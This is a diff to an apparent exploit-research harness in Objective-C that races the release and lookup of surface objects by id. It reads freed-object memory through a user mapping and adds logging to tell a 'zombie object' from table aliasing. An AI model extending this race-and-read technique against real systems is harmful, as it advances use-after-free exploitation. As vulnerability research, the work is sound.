@@ -43,7 +43,7 @@
 #import <time.h>
 #import <unistd.h>
 
-#define P193_BUILD  @"p193-fetchrace-v2-releasedids"
+#define P193_BUILD  @"p193-fetchrace-v3-zombieinfo"
 #define P193_SECONDS 12
 
 static sigjmp_buf p193_jmp;
@@ -95,8 +95,9 @@ struct p193_shared {
     atomic_uint hot_sid;      /* v2: the sid R2 just released (the race id) */
     atomic_ulong r1_lookups, r1_lookNull, r1_alias, r1_magicMiss;
     atomic_ulong r2_creates, r2_fail;
-    atomic_bool dump_valid;   /* first freed-object bytes read through the mapping */
+    atomic_bool dump_valid;   /* first mismatch: 8 qwords + the zombie identity */
     uint64_t dump[8];
+    uint32_t z_rt, z_uc, z_sz;
 };
 
 static void *p193_r1(void *u) {
@@ -122,9 +123,14 @@ static void *p193_r1(void *u) {
             if (rt != sid) atomic_fetch_add(&s->r1_alias, 1);
             if (base && q0 != p193_magic(sid)) {
                 unsigned long n = atomic_fetch_add(&s->r1_magicMiss, 1);
-                if (n == 0 && !atomic_load(&s->dump_valid)) {
+                if (n == 0) {
                     volatile uint64_t *w = (volatile uint64_t *)base;
                     for (int k = 0; k < 8; k++) s->dump[k] = w[k];
+                    /* v3: identify the shape — a zombie object whose PAGES were
+                       rebound (GetID still = sid, content = the next surface)
+                       vs table aliasing (GetID != sid). useCount + size too. */
+                    s->z_rt = rt; s->z_uc = p193_sfUseCount ? p193_sfUseCount(f) : 0;
+                    s->z_sz = p193_sfAllocSz ? p193_sfAllocSz(f) : 0;
                     atomic_store(&s->dump_valid, true);
                 }
             }
@@ -268,6 +274,10 @@ static void *p193_r2(void *u) {
             L([NSString stringWithFormat:@"  magic mismatch on a just-released id: %llu", 
                (unsigned long long)atomic_load(&s->r1_magicMiss)]);
             if (atomic_load(&s->dump_valid)) {
+                L([NSString stringWithFormat:@"  zombie identity: looked-up sid (read at race time) vs GetID=%u "
+                  @"useCount=%u allocSize=%u — GetID==sid + foreign content = the object's "
+                  @"PAGES were rebound (zombie object); GetID!=sid = table aliasing",
+                  s->z_rt, s->z_uc, s->z_sz]);
                 L(@"  the first mismatched read, 8 qwords through the user mapping:");
                 for (int k = 0; k < 8; k++)
                     L([NSString stringWithFormat:@"    +0x%02x 0x%016llx%s", k * 8,
